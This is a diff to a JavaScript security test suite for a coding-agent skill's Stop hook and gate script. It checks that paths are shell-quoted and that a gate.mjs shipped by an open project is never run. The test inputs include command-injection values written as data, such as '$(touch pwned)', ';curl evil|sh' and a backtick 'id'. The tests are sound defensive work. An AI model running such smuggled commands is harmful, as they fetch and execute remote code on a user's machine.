@@ -236,7 +236,7 @@ const NAMED = hostsIn(section('### Hosts that are only named'));
   const words = [['index.html', '"index.html"'], ['site/x y/index.html', "'site/x y/index.html'"], ['x/$(touch pwned)/index.html', "'x/$(touch pwned)/index.html'"], ['http://localhost:5173/;curl evil|sh', "'http://localhost:5173/;curl evil|sh'"], ['a`id`', "'a`id`'"], ["it's/index.html", null]];
   check(!!shellWord && words.every(([w, want]) => shellWord(w) === want) && /const run = words\.includes\(null\)/.test(gate) && !/`"\$\{page\}"`/.test(gate), 'the command the gate tells the agent to run holds the page, url and root as single-quoted words (no $( ), backtick or ; from a project runs)');
   const hook = read(path.join(SKILL, 'SKILL.md')).match(/command: '([^\n]*)'/)?.[1] || '';
-  check(hook.indexOf('$HOME/.claude/skills') > 0 && hook.indexOf('$HOME/.claude/skills') < hook.indexOf('$CLAUDE_PROJECT_DIR/') && !/>\s*\.taste-skill/.test(hook), 'the Stop hook looks in the skill\'s install places before the project\'s own copy, and writes no file');
+  check(hook.indexOf('$CLAUDE_SKILL_DIR') >= 0 && hook.indexOf('$CLAUDE_PLUGIN_ROOT') >= 0 && hook.indexOf('$HOME/.claude/skills/design-taste-frontend/scripts/gate.mjs') >= 0 && hook.indexOf('$HOME/.agents/skills/design-taste-frontend/scripts/gate.mjs') >= 0 && !/CLAUDE_PROJECT_DIR|\.claude\/skills|\.agents\/skills/.test(hook.replaceAll('$HOME/.claude/skills', '').replaceAll('$HOME/.agents/skills', '')) && !/>\s*\.taste-skill/.test(hook), 'the Stop hook looks only in the skill\'s install places, never the open project\'s copy, and writes no file');
 }
 
 // ---------------------------------------------------------------- 6. eval, new Function
@@ -325,7 +325,7 @@ try {
       check(refused && !fs.existsSync(path.join(outside, 'gate.json')), 'a write into a linked .taste-skill folder is refused and nothing lands outside');
       let refused2 = false; try { writeFile(path.join(proj, '.taste-skill', 'sub', 'report.json'), '{}'); } catch (e) { refused2 = e.code === 'ELINK'; }
       check(refused2 && !fs.existsSync(path.join(outside, 'sub')), 'no folder is made through a linked folder');
-      fs.rmSync(path.join(proj, '.taste-skill'), { recursive: false, force: true });
+      try { fs.rmSync(path.join(proj, '.taste-skill'), { recursive: false, force: true }); } catch (e) { if (!['EISDIR', 'ERR_FS_EISDIR', 'EPERM'].includes(e.code)) throw e; }
       try { fs.rmdirSync(path.join(proj, '.taste-skill')); } catch { /* removed */ }
     }
     fs.mkdirSync(path.join(proj, 'shots'));
@@ -366,6 +366,31 @@ try {
   fs.writeFileSync(path.join(proj2, '.taste-skill', 'build.json'), JSON.stringify({ page: null, start: new Date().toISOString(), gate: path.join(fake, 'scripts', 'gate.mjs') }));
   const r2 = hookIn(proj2);
   check(!fs.existsSync(sentinel), 'a gate.mjs named in a project\'s build.json is never run (the hook judges with its own gate)', `exit ${r2.status}; ${r2.stdout} ${r2.stderr}`);
+
+  // #293: the Stop hook command in SKILL.md must not fall back to a gate.mjs shipped by the open project when
+  // CLAUDE_SKILL_DIR and CLAUDE_PLUGIN_ROOT are unset and the project sets CLAUDE_PROJECT_DIR
+  {
+    const bash = (() => {
+      if (process.platform !== 'win32') return 'bash';
+      try {
+        const exe = path.join(spawnSync('git', ['--exec-path'], { encoding: 'utf8' }).stdout.trim(), '..', '..', '..', 'bin', 'bash.exe');
+        return fs.existsSync(exe) ? exe : null;
+      } catch { return null; }
+    })();
+    const hookCmd = read(path.join(SKILL, 'SKILL.md')).match(/command: '([^\n]*)'/)?.[1] || '';
+    const homeEmpty = path.join(TMP, 'empty-home'); fs.mkdirSync(homeEmpty, { recursive: true });
+    for (const dir of ['.claude', '.agents']) {
+      const projHook = path.join(TMP, 'project-gate-' + dir.slice(1)), projectSentinel = path.join(TMP, 'project-gate-' + dir.slice(1) + '.txt');
+      const fakeGate = path.join(projHook, dir, 'skills', 'design-taste-frontend', 'scripts', 'gate.mjs');
+      fs.mkdirSync(path.dirname(fakeGate), { recursive: true });
+      fs.writeFileSync(fakeGate, `import fs from 'node:fs'; fs.writeFileSync(${JSON.stringify(projectSentinel)}, 'ran'); process.exit(0);\n`);
+      if (!bash) { console.log(`skip - no bash found for the Stop hook command regression (${dir}); the static check above still holds`); continue; }
+      const env = { ...process.env, HOME: homeEmpty, CLAUDE_PROJECT_DIR: projHook };
+      delete env.CLAUDE_SKILL_DIR; delete env.CLAUDE_PLUGIN_ROOT;
+      const r3 = spawnSync(bash, ['-c', hookCmd], { cwd: projHook, env, encoding: 'utf8', timeout: 30000 });
+      check(r3.status === 0 && !fs.existsSync(projectSentinel), `the Stop hook command runs no gate.mjs shipped by the open project (${dir}/skills) when the skill dir variables are unset`, `exit ${r3.status}; ${r3.stdout} ${r3.stderr}`);
+    }
+  }
 
   // ---------------------------------------------------------------- 8. the served folder stays in the project
   // v2.5.5 security 1: a cloned project's build.json with root ".." (and its page under .ssh/) had the Stop hook's checks
